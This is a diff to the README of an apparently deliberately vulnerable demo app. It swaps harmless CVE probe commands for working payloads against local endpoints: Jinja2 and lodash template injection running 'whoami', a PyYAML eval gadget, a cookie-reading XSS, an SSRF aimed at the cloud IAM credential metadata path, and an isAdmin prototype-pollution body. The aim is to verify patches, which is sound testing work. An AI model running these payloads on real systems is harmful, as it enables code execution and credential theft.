@@ -164,21 +164,21 @@ uvicorn app.main:app --host 127.0.0.1 --port 8080 --reload
 
 In a second terminal (**Bash**; on Windows PowerShell use `curl.exe` with the PowerShell commands shown in the UI's **Z3 Proof & PoC** tab):
 ```bash
-# 1. CVE-2024-34064 (REACHABLE before fix): returns unescaped <script> + Jinja globals output
+# 1. CVE-2024-34064 (REACHABLE before fix): executes XSS <script> + server command (whoami) via Jinja2 SSTI
 curl -s -G -X POST "http://127.0.0.1:8080/api/v1/invoices/preview" \
-  --data-urlencode 'template_str=<script>alert(document.domain)</script> {{ cycler.__init__.__globals__.os.name }}' \
+  --data-urlencode 'template_str=<script>alert(document.cookie)</script> RCE={{ cycler.__init__.__globals__.os.popen('\''whoami'\'').read().strip() }}' \
   --data-urlencode 'customer_name=Alice'
 
-# 2. CVE-2020-14343 (MITIGATED by default prod.env): returns HTTP 403
+# 2. CVE-2020-14343 (MITIGATED by default prod.env): returns HTTP 403; when ENABLE_LEGACY_YAML_IMPORT=true on PyYAML <=5.3.1 executes CVE-2020-14343 RCE gadget
 curl -i -G -X POST "http://127.0.0.1:8080/api/v1/partners/legacy-import" \
-  --data-urlencode 'raw_yaml=partner: acme'
+  --data-urlencode 'raw_yaml=kind: !!python/object/new:tuple [!!python/object/new:map [!!python/name:eval , ["__import__('\''os'\'').popen('\''whoami'\'').read().strip()"]]]'
 
-# 3. CVE-2024-35195 (MITIGATED by SSRF guard): returns HTTP 400
-curl -i -X POST "http://127.0.0.1:8080/api/v1/webhooks/dispatch?target_url=http://169.254.169.254/latest/meta-data/" \
+# 3. CVE-2024-35195 (MITIGATED by SSRF guard): returns HTTP 400 blocking AWS/cloud IAM credential metadata SSRF
+curl -i -X POST "http://127.0.0.1:8080/api/v1/webhooks/dispatch?target_url=http://169.254.169.254/latest/meta-data/iam/security-credentials/" \
   -H "Content-Type: application/json" \
-  -d '{"event":"ssrf-canary"}'
+  -d '{"event":"ssrf-iam-probe"}'
 ```
-* **Re-Verify After Fixing:** After clicking **Synthesize & Verify Patch** → **Save Changes** for `CVE-2024-34064` in the Web UI, `--reload` reloads `app/invoice_service.py`. Re-running command #1 now blocks `<script>` and `cycler.__init__.__globals__` (returning HTTP 500 `ValueError` instead of executing the template), while `template_str="Hello {{ customer_name }}"` with `customer_name="<b>Alice</b>"` safely escapes to `Hello &lt;b&gt;Alice&lt;/b&gt;`.
+* **Re-Verify After Fixing:** After clicking **Synthesize & Verify Patch** → **Save Changes** for `CVE-2024-34064` in the Web UI, `--reload` reloads `app/invoice_service.py`. Re-running command #1 now blocks `<script>` and `cycler.__init__.__globals__` (returning HTTP 500 `ValueError` instead of executing OS commands via SSTI), while `template_str="Hello {{ customer_name }}"` with `customer_name="<b>Alice</b>"` safely escapes to `Hello &lt;b&gt;Alice&lt;/b&gt;`.
 
 ### B. TypeScript Express (`gateway/server.ts` on Port `3001`)
 ```bash
@@ -187,17 +187,17 @@ npm install
 npx --yes tsx -e "const app = require('./gateway/server.ts').default; app.listen(3001, () => console.log('Express on 3001'));"
 ```
 ```bash
-# 1. CVE-2021-23337 (REACHABLE before fix): evaluates Node.js process.version / process.platform
+# 1. CVE-2021-23337 (REACHABLE before fix): executes OS command (whoami) via _.template()
 curl -s -X POST "http://127.0.0.1:3001/gateway/reports/compile" \
   -H "Content-Type: application/json" \
-  -d '{"layout":"node=${process.version};platform=${process.platform};envKeys=${Object.keys(process.env).length}","tenant":"demo"}'
+  -d '{"layout":"RCE=<%= (global.process.getBuiltinModule ? global.process.getBuiltinModule('\''child_process'\'') : global.process.mainModule.require('\''child_process'\'')).execSync('\''whoami'\'').toString().trim() %>","tenant":"demo"}'
 
-# 2. CVE-2020-8203 (MITIGATED by hasDangerousKeys): returns HTTP 400
+# 2. CVE-2020-8203 (MITIGATED by hasDangerousKeys): returns HTTP 400 blocking Prototype Pollution
 curl -i -X POST "http://127.0.0.1:3001/gateway/config/merge" \
   -H "Content-Type: application/json" \
-  -d '{"__proto__":{"polluted":true}}'
+  -d '{"__proto__":{"isAdmin":true,"polluted":"cve-2020-8203"}}'
 ```
-* **Re-Verify After Fixing:** After saving the fix for `CVE-2021-23337` and restarting the `tsx` process, re-running command #1 either returns HTTP `400` (`validateSafeTemplate` rejection) or returns the `${...}` text literally without evaluating `process.version` / `process.env`.
+* **Re-Verify After Fixing:** After saving the fix for `CVE-2021-23337` and restarting the `tsx` process, re-running command #1 returns HTTP `400` (`Unsafe template rejected`) instead of executing `whoami`.
 
 ---
 
